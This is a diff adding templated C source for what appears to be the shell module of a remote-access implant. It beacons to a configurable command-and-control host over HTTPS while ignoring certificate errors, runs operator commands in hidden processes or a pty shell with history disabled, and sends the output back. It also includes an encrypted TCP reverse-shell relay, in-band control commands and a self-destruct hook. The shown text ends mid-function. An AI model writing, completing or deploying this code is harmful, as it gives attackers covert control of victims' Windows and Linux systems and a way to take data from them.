@@ -1,0 +1,976 @@
+#include "mod_shell.h"
+#include "c2_cmd.h"
+#include "c2_exfil.h"
+
+{% set has_selfdestruct = config.capabilities | selectattr('name', 'equalto', 'selfdestruct') | list | length > 0 %}
+{% if has_selfdestruct %}
+#include "mod_selfdestruct.h"
+{% endif %}
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <windows.h>
+#include <lmcons.h>
+#ifdef HTTP_TRANSPORT
+#include <winhttp.h>
+#include "winhttp_dynamic.h"
+#endif
+#include "builtin_tools.h"
+#else
+#include <unistd.h>
+#include <sys/socket.h>
+#include <sys/wait.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <netdb.h>
+#include <pty.h>
+#include <sys/select.h>
+#include <fcntl.h>
+#include <errno.h>
+#include <signal.h>
+#endif
+
+#include <stdio.h>
+#include <string.h>
+#include <stdlib.h>
+#include <time.h>
+#include "proc_utils.h"
+
+{% set hp = config.http_profile | default({}, true) %}
+{% if hp.get('user_agent') %}
+#define HT_UA "{{ hp.get('user_agent') }}"
+{% endif %}
+{% if hp.get('cookie') %}
+#define HT_COOKIE "{{ hp.get('cookie') }}"
+{% endif %}
+{% if hp.get('headers') %}
+#define HT_PROFILE_EXTRA "{% for k, v in hp.get('headers').items() %}{{ k }}: {{ v }}\r\n{% endfor %}"
+{% endif %}
+
+{% if config.transport_key is defined and config.transport_key %}
+#include "c2_aes.h"
+static const uint8_t _shell_aes_key[] = {{ config.transport_key }};
+{% endif %}
+
+#if defined(_WIN32) && defined(HTTP_TRANSPORT)
+
+#define HT_HOST  "{{ config.c2_host }}"
+#ifdef HT_PORT_OVERRIDE
+#define HT_PORT  HT_PORT_OVERRIDE
+#else
+#define HT_PORT  {{ config.http_port | default(8443) }}
+#endif
+#define HT_SSL   1
+#define HT_AUTH_TOKEN "{{ config.http_auth_token | default('') }}"
+
+static char g_http_shell_sid[17] = {0};
+static char g_http_shell_cwd[MAX_PATH] = {0};
+static DWORD g_http_shell_last_poll = 0;
+
+static void http_shell_init_sid(void) {
+    if (g_http_shell_sid[0]) return;
+    char h[64] = {0}, u[64] = {0};
+    DWORD sz;
+    sz = sizeof(h); GetComputerNameA(h, &sz);
+    sz = sizeof(u); GetUserNameA(u, &sz);
+    unsigned long long v = 5381;
+    for (char *p = h; *p; p++) v = ((v << 5) + v) + (unsigned char)*p;
+    for (char *p = u; *p; p++) v = ((v << 5) + v) + (unsigned char)*p;
+    v = ((v << 5) + v) + (unsigned long long)GetCurrentProcessId();
+    snprintf(g_http_shell_sid, sizeof(g_http_shell_sid), "%016llx", v);
+    GetCurrentDirectoryA(MAX_PATH, g_http_shell_cwd);
+}
+
+static char *http_shell_request(const char *path, const char *headers,
+                                const void *body, DWORD blen) {
+    wchar_t whost[256], wpath[512], whdrs[1400];
+    MultiByteToWideChar(CP_ACP, 0, HT_HOST, -1, whost, 256);
+    MultiByteToWideChar(CP_ACP, 0, path, -1, wpath, 512);
+
+    char allh[1400];
+    allh[0] = '\0';
+#ifdef HT_COOKIE
+    snprintf(allh, sizeof(allh), "Cookie: %s\r\n", HT_COOKIE);
+#endif
+#ifdef HT_PROFILE_EXTRA
+    strncat(allh, HT_PROFILE_EXTRA, sizeof(allh) - strlen(allh) - 1);
+#endif
+    if (headers && headers[0])
+        strncat(allh, headers, sizeof(allh) - strlen(allh) - 1);
+
+#ifdef HT_UA
+    wchar_t wua[256];
+    MultiByteToWideChar(CP_ACP, 0, HT_UA, -1, wua, 256);
+#else
+    const wchar_t *wua = L"Mozilla/5.0 (Windows NT 10.0; Win64; x64)";
+#endif
+    HINTERNET hSess = WinHttpOpen(wua,
+        WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+        WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!hSess) return NULL;
+
+    HINTERNET hConn = WinHttpConnect(hSess, whost, (INTERNET_PORT)HT_PORT, 0);
+    if (!hConn) { WinHttpCloseHandle(hSess); return NULL; }
+
+    HINTERNET hReq = WinHttpOpenRequest(hConn,
+        (body && blen > 0) ? L"POST" : L"GET",
+        wpath, NULL, WINHTTP_NO_REFERER,
+        WINHTTP_DEFAULT_ACCEPT_TYPES, HT_SSL ? WINHTTP_FLAG_SECURE : 0);
+    if (!hReq) {
+        WinHttpCloseHandle(hConn); WinHttpCloseHandle(hSess); return NULL;
+    }
+
+    if (HT_SSL) {
+        DWORD opt = SECURITY_FLAG_IGNORE_UNKNOWN_CA |
+                    SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE |
+                    SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
+                    SECURITY_FLAG_IGNORE_CERT_DATE_INVALID;
+        WinHttpSetOption(hReq, WINHTTP_OPTION_SECURITY_FLAGS, &opt, sizeof(opt));
+    }
+
+    if (allh[0])
+        MultiByteToWideChar(CP_ACP, 0, allh, -1, whdrs, 1400);
+    else
+        whdrs[0] = L'\0';
+
+    BOOL ok = WinHttpSendRequest(hReq,
+        allh[0] ? whdrs : WINHTTP_NO_ADDITIONAL_HEADERS,
+        allh[0] ? (DWORD)-1L : 0,
+        (LPVOID)body, blen, blen, 0);
+    if (!ok || !WinHttpReceiveResponse(hReq, NULL)) {
+        WinHttpCloseHandle(hReq); WinHttpCloseHandle(hConn);
+        WinHttpCloseHandle(hSess); return NULL;
+    }
+
+    DWORD status = 0, status_len = sizeof(status);
+    if (WinHttpQueryHeaders(hReq,
+            WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+            WINHTTP_HEADER_NAME_BY_INDEX, &status, &status_len,
+            WINHTTP_NO_HEADER_INDEX) && status >= 400) {
+        WinHttpCloseHandle(hReq);
+        WinHttpCloseHandle(hConn);
+        WinHttpCloseHandle(hSess);
+        char *empty = (char *)calloc(1, 1);
+        return empty;
+    }
+
+    char *buf = NULL;
+    DWORD total = 0, avail = 0;
+    while (WinHttpQueryDataAvailable(hReq, &avail) && avail > 0) {
+        char *tmp = (char *)realloc(buf, total + avail + 1);
+        if (!tmp) break;
+        buf = tmp;
+        DWORD nread = 0;
+        if (!WinHttpReadData(hReq, buf + total, avail, &nread)) break;
+        total += nread;
+        buf[total] = '\0';
+    }
+
+    WinHttpCloseHandle(hReq);
+    WinHttpCloseHandle(hConn);
+    WinHttpCloseHandle(hSess);
+    return buf;
+}
+
+static void http_shell_post(const char *data, int len) {
+    if (!data || len <= 0) return;
+    http_shell_init_sid();
+    char path[96], hdrs[256];
+    snprintf(path, sizeof(path), "/api/shell/%s/out", g_http_shell_sid);
+    snprintf(hdrs, sizeof(hdrs),
+        "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Grevikt-Build: %s\r\n",
+        g_http_shell_sid, HT_AUTH_TOKEN);
+    char *r = http_shell_request(path, hdrs, data, (DWORD)len);
+    if (r) free(r);
+}
+
+static void http_shell_send_text(const char *text) {
+    http_shell_post(text, (int)strlen(text));
+}
+
+static void http_shell_exec(const char *cmd_in) {
+    if (!cmd_in || !cmd_in[0]) return;
+
+    char cmd[1024];
+    strncpy(cmd, cmd_in, sizeof(cmd) - 1);
+    cmd[sizeof(cmd) - 1] = '\0';
+    while (cmd[0] && (cmd[strlen(cmd) - 1] == '\r' || cmd[strlen(cmd) - 1] == '\n'))
+        cmd[strlen(cmd) - 1] = '\0';
+
+    if (cmd[0] == '!') {
+        bt_dispatch(cmd, http_shell_post);
+        return;
+    }
+
+    if (strcmp(cmd, "pwd") == 0 || strcmp(cmd, "cd") == 0) {
+        char msg[MAX_PATH + 8];
+        snprintf(msg, sizeof(msg), "%s\r\n", g_http_shell_cwd);
+        http_shell_send_text(msg);
+        return;
+    }
+
+    if (strncmp(cmd, "cd ", 3) == 0) {
+        char target[MAX_PATH];
+        strncpy(target, cmd + 3, sizeof(target) - 1);
+        target[sizeof(target) - 1] = '\0';
+        if (SetCurrentDirectoryA(g_http_shell_cwd) && SetCurrentDirectoryA(target)) {
+            GetCurrentDirectoryA(MAX_PATH, g_http_shell_cwd);
+            char msg[MAX_PATH + 8];
+            snprintf(msg, sizeof(msg), "%s\r\n", g_http_shell_cwd);
+            http_shell_send_text(msg);
+        } else {
+            http_shell_send_text("[shell] directory not found\r\n");
+        }
+        return;
+    }
+
+    HANDLE out_r, out_w;
+    SECURITY_ATTRIBUTES sa = { sizeof(sa), NULL, TRUE };
+    if (!CreatePipe(&out_r, &out_w, &sa, 0)) {
+        http_shell_send_text("[shell] pipe failed\r\n");
+        return;
+    }
+    SetHandleInformation(out_r, HANDLE_FLAG_INHERIT, 0);
+
+    char full[1400];
+    snprintf(full, sizeof(full), "cmd.exe /c %s", cmd);
+
+    proc_opts po = PROC_OPTS_DEFAULT;
+    po.hidden = TRUE;
+    po.inherit_handles = TRUE;
+    po.stdout_h = out_w;
+    po.stderr_h = out_w;
+    po.stdin_h  = GetStdHandle(STD_INPUT_HANDLE);
+
+    proc_result pr;
+    int rc = proc_create(NULL, full, g_http_shell_cwd, &po, &pr);
+    CloseHandle(out_w);
+    if (rc != 0) {
+        CloseHandle(out_r);
+        http_shell_send_text("[shell] CreateProcess failed\r\n");
+        return;
+    }
+
+    char buf[4096];
+    DWORD n;
+    int any = 0;
+    while (1) {
+        BOOL rr = ReadFile(out_r, buf, sizeof(buf), &n, NULL);
+        if (!rr || n == 0) break;
+        any = 1;
+        http_shell_post(buf, (int)n);
+    }
+    WaitForSingleObject(pr.hProcess, 1000);
+    proc_result_close(&pr);
+    CloseHandle(out_r);
+    if (!any) http_shell_send_text("(no output)\r\n");
+}
+
+static int http_shell_poll(void) {
+    http_shell_init_sid();
+    DWORD now = GetTickCount();
+    if (g_http_shell_last_poll && now - g_http_shell_last_poll < 500) return 0;
+    g_http_shell_last_poll = now;
+
+    char path[96], hdrs[192];
+    snprintf(path, sizeof(path), "/api/shell/%s/in", g_http_shell_sid);
+    snprintf(hdrs, sizeof(hdrs), "X-ID: %s\r\nX-Grevikt-Build: %s\r\n",
+        g_http_shell_sid, HT_AUTH_TOKEN);
+    char *cmd = http_shell_request(path, hdrs, NULL, 0);
+    if (!cmd) return -1;
+    if (cmd[0]) http_shell_exec(cmd);
+    free(cmd);
+    return 0;
+}
+
+#elif !defined(_WIN32) && defined(HTTP_TRANSPORT)
+
+#define HT_HOST  "{{ config.c2_host }}"
+#ifdef HT_PORT_OVERRIDE
+#define HT_PORT  HT_PORT_OVERRIDE
+#else
+#define HT_PORT  {{ config.http_port | default(8443) }}
+#endif
+#define HT_SSL   1
+#define HT_AUTH_TOKEN "{{ config.http_auth_token | default('') }}"
+
+static char g_http_shell_sid[17] = {0};
+static char g_http_shell_cwd[512] = {0};
+static time_t g_http_shell_last_poll = 0;
+
+static void http_shell_init_sid(void) {
+    if (g_http_shell_sid[0]) return;
+    char h[64] = {0}, u[64] = {0};
+    gethostname(h, sizeof(h) - 1);
+    const char *eu = getenv("USER");
+    if (eu) strncpy(u, eu, sizeof(u) - 1);
+    unsigned long long v = 5381;
+    for (char *p = h; *p; p++) v = ((v << 5) + v) + (unsigned char)*p;
+    for (char *p = u; *p; p++) v = ((v << 5) + v) + (unsigned char)*p;
+    v = ((v << 5) + v) + (unsigned long long)getpid();
+    snprintf(g_http_shell_sid, sizeof(g_http_shell_sid), "%016llx", v);
+    getcwd(g_http_shell_cwd, sizeof(g_http_shell_cwd));
+}
+
+static char *linux_http_request(const char *path, const char *extra_hdrs,
+                                 const void *body, int blen) {
+    char url[512];
+    snprintf(url, sizeof(url), "%s://%s:%d%s",
+             HT_SSL ? "https" : "http", HT_HOST, HT_PORT, path);
+
+    char tmpfile[] = "/tmp/.sh_XXXXXX";
+    int tfd = mkstemp(tmpfile);
+    if (tfd < 0) return NULL;
+    close(tfd);
+
+    char bodyfile[] = "/tmp/.shb_XXXXXX";
+    int bfd = -1;
+    if (body && blen > 0) {
+        bfd = mkstemp(bodyfile);
+        if (bfd >= 0) { write(bfd, body, blen); close(bfd); }
+    }
+
+    char cmd[2048];
+    int pos = 0;
+    pos += snprintf(cmd + pos, sizeof(cmd) - pos,
+        "curl -sk --max-time 15 -o '%s'", tmpfile);
+
+    if (extra_hdrs && extra_hdrs[0]) {
+        char hcopy[512];
+        strncpy(hcopy, extra_hdrs, sizeof(hcopy) - 1);
+        hcopy[sizeof(hcopy) - 1] = '\0';
+        char *line = hcopy;
+        while (line && *line) {
+            char *end = strstr(line, "\r\n");
+            if (end) *end = '\0';
+            if (line[0]) pos += snprintf(cmd + pos, sizeof(cmd) - pos, " -H '%s'", line);
+            if (end) line = end + 2; else break;
+        }
+    }
+#ifdef HT_UA
+    if (HT_UA[0]) pos += snprintf(cmd + pos, sizeof(cmd) - pos, " -A '%s'", HT_UA);
+#endif
+#ifdef HT_COOKIE
+    if (HT_COOKIE[0]) pos += snprintf(cmd + pos, sizeof(cmd) - pos, " -b '%s'", HT_COOKIE);
+#endif
+#ifdef HT_PROFILE_EXTRA
+    {
+        char pe[512]; strncpy(pe, HT_PROFILE_EXTRA, sizeof(pe)-1); pe[sizeof(pe)-1]='\0';
+        char *line = pe;
+        while (line && *line) {
+            char *end2 = strstr(line, "\r\n"); if (end2) *end2='\0';
+            if (*line) pos += snprintf(cmd + pos, sizeof(cmd) - pos, " -H '%s'", line);
+            if (end2) line=end2+2; else break;
+        }
+    }
+#endif
+
+    if (body && blen > 0 && bfd >= 0)
+        pos += snprintf(cmd + pos, sizeof(cmd) - pos, " -X POST --data-binary @'%s'", bodyfile);
+
+    pos += snprintf(cmd + pos, sizeof(cmd) - pos, " '%s' 2>/dev/null", url);
+    int rc = system(cmd);
+    if (bfd >= 0) unlink(bodyfile);
+    if (rc != 0) { unlink(tmpfile); return NULL; }
+
+    FILE *f = fopen(tmpfile, "rb");
+    unlink(tmpfile);
+    if (!f) return NULL;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    char *buf = (char *)calloc(1, sz + 1);
+    if (buf && sz > 0) fread(buf, 1, sz, f);
+    fclose(f);
+    return buf;
+}
+
+static void linux_http_shell_post(const char *data, int len) {
+    if (!data || len <= 0) return;
+    http_shell_init_sid();
+    char path[96], hdrs[256];
+    snprintf(path, sizeof(path), "/api/shell/%s/out", g_http_shell_sid);
+    snprintf(hdrs, sizeof(hdrs),
+        "Content-Type: application/octet-stream\r\nX-ID: %s\r\nX-Grevikt-Build: %s\r\n",
+        g_http_shell_sid, HT_AUTH_TOKEN);
+    char *r = linux_http_request(path, hdrs, data, len);
+    if (r) free(r);
+}
+
+static void linux_http_shell_exec(const char *cmd_in) {
+    if (!cmd_in || !cmd_in[0]) return;
+
+    char cmd[1024];
+    strncpy(cmd, cmd_in, sizeof(cmd) - 1);
+    cmd[sizeof(cmd) - 1] = '\0';
+    while (cmd[0] && (cmd[strlen(cmd) - 1] == '\r' || cmd[strlen(cmd) - 1] == '\n'))
+        cmd[strlen(cmd) - 1] = '\0';
+
+    if (strcmp(cmd, "pwd") == 0 || strcmp(cmd, "cd") == 0) {
+        char msg[520];
+        snprintf(msg, sizeof(msg), "%s\n", g_http_shell_cwd);
+        linux_http_shell_post(msg, (int)strlen(msg));
+        return;
+    }
+
+    if (strncmp(cmd, "cd ", 3) == 0) {
+        if (chdir(g_http_shell_cwd) == 0 && chdir(cmd + 3) == 0) {
+            getcwd(g_http_shell_cwd, sizeof(g_http_shell_cwd));
+            char msg[520];
+            snprintf(msg, sizeof(msg), "%s\n", g_http_shell_cwd);
+            linux_http_shell_post(msg, (int)strlen(msg));
+        } else {
+            linux_http_shell_post("[shell] directory not found\n", 28);
+        }
+        return;
+    }
+
+    char full[1200];
+    snprintf(full, sizeof(full), "cd '%s' 2>/dev/null; %s 2>&1", g_http_shell_cwd, cmd);
+    FILE *p = popen(full, "r");
+    if (!p) {
+        linux_http_shell_post("[shell] popen failed\n", 21);
+        return;
+    }
+    char buf[4096];
+    int any = 0;
+    while (1) {
+        size_t n = fread(buf, 1, sizeof(buf), p);
+        if (n <= 0) break;
+        any = 1;
+        linux_http_shell_post(buf, (int)n);
+    }
+    pclose(p);
+    if (!any) linux_http_shell_post("(no output)\n", 12);
+}
+
+static int linux_http_shell_poll(void) {
+    http_shell_init_sid();
+    time_t now = time(NULL);
+    if (g_http_shell_last_poll && now - g_http_shell_last_poll < 1) return 0;
+    g_http_shell_last_poll = now;
+
+    char path[96], hdrs[192];
+    snprintf(path, sizeof(path), "/api/shell/%s/in", g_http_shell_sid);
+    snprintf(hdrs, sizeof(hdrs), "X-ID: %s\r\nX-Grevikt-Build: %s\r\n",
+        g_http_shell_sid, HT_AUTH_TOKEN);
+    char *cmd = linux_http_request(path, hdrs, NULL, 0);
+    if (!cmd) return -1;
+    if (cmd[0]) linux_http_shell_exec(cmd);
+    free(cmd);
+    return 0;
+}
+
+#endif
+
+#ifndef _WIN32
+static void linux_pty_shell(int sock
+{% if config.transport_key is defined and config.transport_key %}
+    , aes256_ctr_t *_ctr_recv, aes256_ctr_t *_ctr_send
+{% endif %}
+) {
+    int master;
+    pid_t pid = forkpty(&master, NULL, NULL, NULL);
+    if (pid < 0) return;
+    if (pid == 0) {
+        const char *sh = "/bin/sh";
+{% if mod.shell_binary is defined and mod.shell_binary %}
+        sh = "{{ mod.shell_binary }}";
+{% else %}
+        if (access("/bin/bash", X_OK) == 0) sh = "/bin/bash";
+{% endif %}
+        setenv("TERM", "xterm", 1);
+        setenv("HISTFILE", "/dev/null", 1);
+        execl(sh, sh, NULL);
+        _exit(1);
+    }
+    fcntl(master, F_SETFL, fcntl(master, F_GETFL) | O_NONBLOCK);
+    fcntl(sock, F_SETFL, fcntl(sock, F_GETFL) | O_NONBLOCK);
+
+    char buf[4096];
+    while (1) {
+        fd_set rfds;
+        FD_ZERO(&rfds);
+        FD_SET(master, &rfds);
+        FD_SET(sock, &rfds);
+        int maxfd = master > sock ? master : sock;
+        struct timeval tv = { 0, 100000 };
+        int ret = select(maxfd + 1, &rfds, NULL, NULL, &tv);
+        if (ret < 0) break;
+
+        if (FD_ISSET(sock, &rfds)) {
+            int n = (int)read(sock, buf, sizeof(buf));
+            if (n <= 0) break;
+{% if config.transport_key is defined and config.transport_key %}
+            if (_ctr_recv) aes256_ctr_crypt(_ctr_recv, (uint8_t *)buf, n);
+{% endif %}
+            /* Intercept \x01C2:cmd\n — route to C2 handler, don't send to shell */
+            if (n > 4 && (unsigned char)buf[0] == 0x01 &&
+                buf[1] == 'C' && buf[2] == '2' && buf[3] == ':') {
+                buf[n] = '\0';
+                char *nl = (char *)memchr(buf + 4, '\n', n - 4);
+                if (nl) {
+                    int cmd_len = (int)(nl - (buf + 4));
+                    if (cmd_len > 0 && cmd_len < 512) {
+                        char _c2cmd[512] = {0};
+                        memcpy(_c2cmd, buf + 4, cmd_len);
+{% if has_selfdestruct %}
+                        if (strcmp(_c2cmd, "selfdestruct") == 0) {
+                            mod_selfdestruct_now();
+                        }
+{% endif %}
+                        c2_cmd_set(_c2cmd);
+                    }
+                    /* forward any data after the newline to the shell */
+                    int rem_off = (int)(nl - buf) + 1;
+                    int rem = n - rem_off;
+                    if (rem > 0) {
+                        if (write(master, buf + rem_off, rem) <= 0) break;
+                    }
+                    continue;
+                }
+            }
+            if (write(master, buf, n) <= 0) break;
+        }
+        if (FD_ISSET(master, &rfds)) {
+            int n = (int)read(master, buf, sizeof(buf));
+            if (n <= 0) {
+                if (n < 0 && (errno == EAGAIN || errno == EIO)) {
+                    int status;
+                    if (waitpid(pid, &status, WNOHANG) > 0) break;
+                    continue;
+                }
+                break;
+            }
+{% if config.transport_key is defined and config.transport_key %}
+            if (_ctr_send) aes256_ctr_crypt(_ctr_send, (uint8_t *)buf, n);
+{% endif %}
+            int sent = 0;
+            while (sent < n) {
+                int w = (int)send(sock, buf + sent, n - sent, MSG_NOSIGNAL);
+                if (w <= 0) goto done;
+                sent += w;
+            }
+        }
+
+        {
+            int status;
+            if (waitpid(pid, &status, WNOHANG) > 0) break;
+        }
+    }
+done:
+    close(master);
+    kill(pid, SIGKILL);
+    waitpid(pid, NULL, 0);
+}
+#endif
+
+/* ── Multiplexed TCP shell state (used for TCP non-HTTP transport) ─────── */
+#ifndef HTTP_TRANSPORT
+#ifdef _WIN32
+static HANDLE g_mux_proc    = INVALID_HANDLE_VALUE;
+static HANDLE g_mux_stdin_w = INVALID_HANDLE_VALUE;
+static HANDLE g_mux_stdout_r= INVALID_HANDLE_VALUE;
+static volatile int g_mux_active = 0;
+static char  g_mux_input_buf[4096];
+static volatile int g_mux_input_len = 0;
+static HANDLE g_mux_input_mtx = NULL;
+#else
+static int g_mux_proc   = -1;
+static int g_mux_stdin_w= -1;
+static int g_mux_stdout_r=-1;
+static volatile int g_mux_active = 0;
+static char  g_mux_input_buf[4096];
+static volatile int g_mux_input_len = 0;
+#include <pthread.h>
+static pthread_mutex_t g_mux_input_mtx = PTHREAD_MUTEX_INITIALIZER;
+#endif
+#endif /* !HTTP_TRANSPORT */
+
+int mod_shell_init(void) {
+#ifndef HTTP_TRANSPORT
+#ifdef _WIN32
+    g_mux_input_mtx = CreateMutexA(NULL, FALSE, NULL);
+#endif
+#endif
+    return 0;
+}
+
+void mod_shell_cleanup(void) {
+}
+
+void mod_shell_set_input(const char *data, int len) {
+#ifndef HTTP_TRANSPORT
+    if (!data || len <= 0) return;
+#ifdef _WIN32
+    if (g_mux_input_mtx) WaitForSingleObject(g_mux_input_mtx, INFINITE);
+#else
+    pthread_mutex_lock(&g_mux_input_mtx);
+#endif
+    int copy = len;
+    if (g_mux_input_len + copy > (int)sizeof(g_mux_input_buf))
+        copy = (int)sizeof(g_mux_input_buf) - g_mux_input_len;
+    if (copy > 0) {
+        memcpy(g_mux_input_buf + g_mux_input_len, data, copy);
+        g_mux_input_len += copy;
+    }
+#ifdef _WIN32
+    if (g_mux_input_mtx) ReleaseMutex(g_mux_input_mtx);
+#else
+    pthread_mutex_unlock(&g_mux_input_mtx);
+#endif
+#else
+    (void)data; (void)len;
+#endif
+}
+
+int mod_shell_is_active(void) {
+#ifndef HTTP_TRANSPORT
+    return g_mux_active;
+#else
+    return 0;
+#endif
+}
+
+void mod_shell_kill(void) {
+#ifndef HTTP_TRANSPORT
+    g_mux_active = 0;
+#endif
+}
+
+#ifdef _WIN32
+
+typedef struct {
+    SOCKET  sock;
+    HANDLE  pipe_write;
+{% if config.transport_key is defined and config.transport_key %}
+    aes256_ctr_t *ctr;
+    aes256_ctr_t *out_ctr;
+{% endif %}
+} RelayIn;
+
+typedef struct {
+    SOCKET  sock;
+    HANDLE  pipe_read;
+{% if config.transport_key is defined and config.transport_key %}
+    aes256_ctr_t *ctr;
+{% endif %}
+} RelayOut;
+
+static SOCKET g_bt_sock = INVALID_SOCKET;
+{% if config.transport_key is defined and config.transport_key %}
+static aes256_ctr_t *g_bt_ctr = NULL;
+{% endif %}
+
+static void bt_tcp_emit(const char *data, int len) {
+    if (g_bt_sock == INVALID_SOCKET || !data || len <= 0) return;
+    char stack[4096];
+    char *tmp = len <= (int)sizeof(stack) ? stack : (char *)malloc(len);
+    if (!tmp) return;
+    memcpy(tmp, data, len);
+{% if config.transport_key is defined and config.transport_key %}
+    if (g_bt_ctr)
+        aes256_ctr_crypt(g_bt_ctr, (uint8_t *)tmp, len);
+{% endif %}
+    int sent = 0;
+    while (sent < len) {
+        int s = send(g_bt_sock, tmp + sent, len - sent, 0);
+        if (s <= 0) break;
+        sent += s;
+    }
+    if (tmp != stack) free(tmp);
+}
+
+static DWORD WINAPI relay_in(LPVOID param) {
+    RelayIn *r = (RelayIn *)param;
+    char buf[4097];
+    while (1) {
+        int n = recv(r->sock, buf, sizeof(buf) - 1, 0);
+        if (n <= 0) break;
+
+{% if config.transport_key is defined and config.transport_key %}
+        if (r->ctr) aes256_ctr_crypt(r->ctr, (uint8_t *)buf, n);
+{% endif %}
+
+        if (n > 4 && (unsigned char)buf[0] == 0x01 &&
+            buf[1] == 'C' && buf[2] == '2' && buf[3] == ':') {
+            buf[n] = '\0';
+            char *nl = (char *)memchr(buf + 4, '\n', n - 4);
+            if (nl) {
+                int cmd_len = (int)(nl - (buf + 4));
+                if (cmd_len > 0 && cmd_len < 512) {
+                    char cmd[512] = {0};
+                    memcpy(cmd, buf + 4, cmd_len);
+
+{% if has_selfdestruct %}
+                    if (strcmp(cmd, "selfdestruct") == 0) {
+                        mod_selfdestruct_now();
+                    }
+{% endif %}
+
+                    c2_cmd_set(cmd);
+                }
+
+                int rem_off = (int)(nl - buf) + 1;
+                int rem = n - rem_off;
+                if (rem > 0) {
+                    DWORD written;
+                    WriteFile(r->pipe_write, buf + rem_off, rem, &written, NULL);
+                }
+                continue;
+            }
+        }
+
+        if (n > 1 && buf[0] == '!') {
+            buf[n] = '\0';
+            while (n > 0 && (buf[n-1] == '\r' || buf[n-1] == '\n')) buf[--n] = '\0';
+            g_bt_sock = r->sock;
+{% if config.transport_key is defined and config.transport_key %}
+            g_bt_ctr = r->out_ctr;
+{% endif %}
+            bt_dispatch(buf, bt_tcp_emit);
+            g_bt_sock = INVALID_SOCKET;
+            continue;
+        }
+
+        DWORD written;
+        if (!WriteFile(r->pipe_write, buf, n, &written, NULL)) break;
+    }
+    CloseHandle(r->pipe_write);
+    return 0;
+}
+
+static DWORD WINAPI relay_out(LPVOID param) {
+    RelayOut *r = (RelayOut *)param;
+    char buf[4096];
+    DWORD n;
+    while (ReadFile(r->pipe_read, buf, sizeof(buf), &n, NULL) && n > 0) {
+
+{% if config.transport_key is defined and config.transport_key %}
+        if (r->ctr) aes256_ctr_crypt(r->ctr, (uint8_t *)buf, (int)n);
+{% endif %}
+        int sent = 0;
+        while (sent < (int)n) {
+            int s = send(r->sock, buf + sent, n - sent, 0);
+            if (s <= 0) goto done;
+            sent += s;
+        }
+    }
+done:
+    CloseHandle(r->pipe_read);
+    return 0;
+}
+
+static int shell_windows(SOCKET sock) {
+
+{% if config.transport_key is defined and config.transport_key %}
+    send(sock, (const char *)_shell_aes_key, 4, 0);
+    BYTE _w_nonces[32] = {0};
+    { HCRYPTPROV _hp = 0; if (CryptAcquireContextA(&_hp, NULL, NULL, PROV_RSA_FULL, CRYPT_VERIFYCONTEXT|CRYPT_SILENT)) { CryptGenRandom(_hp, 32, _w_nonces); CryptReleaseContext(_hp, 0); } }
+    send(sock, (const char *)_w_nonces, 32, 0);
+    aes256_ctr_t _w_ctr_recv, _w_ctr_send;
+    aes256_ctr_init(&_w_ctr_recv, _shell_aes_key, _w_nonces + 16);
+    aes256_ctr_init(&_w_ctr_send, _shell_aes_key, _w_nonces);
+{% endif %}
+
+    HANDLE pipe_stdin_r,  pipe_stdin_w;
+    HANDLE pipe_stdout_r, pipe_stdout_w;
+
+    SECURITY_ATTRIBUTES sa = { sizeof(sa), NULL, TRUE };
+
+    if (!CreatePipe(&pipe_stdin_r,  &pipe_stdin_w,  &sa, 0)) return -1;
+    if (!CreatePipe(&pipe_stdout_r, &pipe_stdout_w, &sa, 0)) {
+        CloseHandle(pipe_stdin_r); CloseHandle(pipe_stdin_w);
+        return -1;
+    }
+
+    SetHandleInformation(pipe_stdin_w,  HANDLE_FLAG_INHERIT, 0);
+    SetHandleInformation(pipe_stdout_r, HANDLE_FLAG_INHERIT, 0);
+
+{% if mod.shell_binary is defined and mod.shell_binary %}
+    char shell[] = "{{ mod.shell_binary }}";
+{% else %}
+    char shell[] = "cmd.exe";
+{% endif %}
+
+    proc_opts po = PROC_OPTS_DEFAULT;
+    po.hidden = TRUE;
+    po.inherit_handles = TRUE;
+    po.stdin_h  = pipe_stdin_r;
+    po.stdout_h = pipe_stdout_w;
+    po.stderr_h = pipe_stdout_w;
+
+    proc_result pr;
+    if (proc_create(NULL, shell, NULL, &po, &pr) != 0) {
+        CloseHandle(pipe_stdin_r);  CloseHandle(pipe_stdin_w);
+        CloseHandle(pipe_stdout_r); CloseHandle(pipe_stdout_w);
+        return -1;
+    }
+
+    CloseHandle(pipe_stdin_r);
+    CloseHandle(pipe_stdout_w);
+
+{% if config.transport_key is defined and config.transport_key %}
+    RelayOut ro = { sock, pipe_stdout_r, &_w_ctr_send };
+    RelayIn  ri = { sock, pipe_stdin_w, &_w_ctr_recv, &_w_ctr_send };
+{% else %}
+    RelayOut ro = { sock, pipe_stdout_r };
+    RelayIn  ri = { sock, pipe_stdin_w };
+{% endif %}
+
+    HANDLE t1 = CreateThread(NULL, 0, relay_in,  &ri, 0, NULL);
+    HANDLE t2 = CreateThread(NULL, 0, relay_out, &ro, 0, NULL);
+
+    WaitForSingleObject(pr.hProcess, INFINITE);
+
+    proc_result_close(&pr);
+    if (t1) { WaitForSingleObject(t1, 3000); CloseHandle(t1); }
+    if (t2) { WaitForSingleObject(t2, 3000); CloseHandle(t2); }
+
+    return 0;
+}
+#endif 
+
+int mod_shell_tick(const char *host, int port) {
+#if defined(_WIN32) && defined(HTTP_TRANSPORT)
+    (void)host; (void)port;
+    return http_shell_poll();
+#elif !defined(_WIN32) && defined(HTTP_TRANSPORT)
+    (void)host; (void)port;
+    return linux_http_shell_poll();
+#else
+    /* TCP transport: shell is multiplexed over the exfil channel */
+    (void)host; (void)port;
+#ifdef _WIN32
+    if (!g_mux_active || g_mux_stdout_r == INVALID_HANDLE_VALUE) return 0;
+    /* Check if process exited */
+    if (WaitForSingleObject(g_mux_proc, 0) == WAIT_OBJECT_0) {
+        g_mux_active = 0;
+        CloseHandle(g_mux_proc);    g_mux_proc     = INVALID_HANDLE_VALUE;
+        CloseHandle(g_mux_stdout_r);g_mux_stdout_r = INVALID_HANDLE_VALUE;
+        CloseHandle(g_mux_stdin_w); g_mux_stdin_w  = INVALID_HANDLE_VALUE;
+        return 0;
+    }
